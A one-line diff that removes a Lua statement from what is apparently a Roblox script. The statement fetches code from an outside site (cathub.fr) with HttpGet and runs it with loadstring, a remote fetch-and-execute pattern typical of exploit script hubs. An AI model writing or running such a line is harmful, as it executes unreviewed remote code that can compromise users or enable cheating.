@@ -1,1 +1,0 @@
-loadstring(game:HttpGet("https://cathub.fr/load/e78a330ca20c5c214f4233196230d7ae"))()
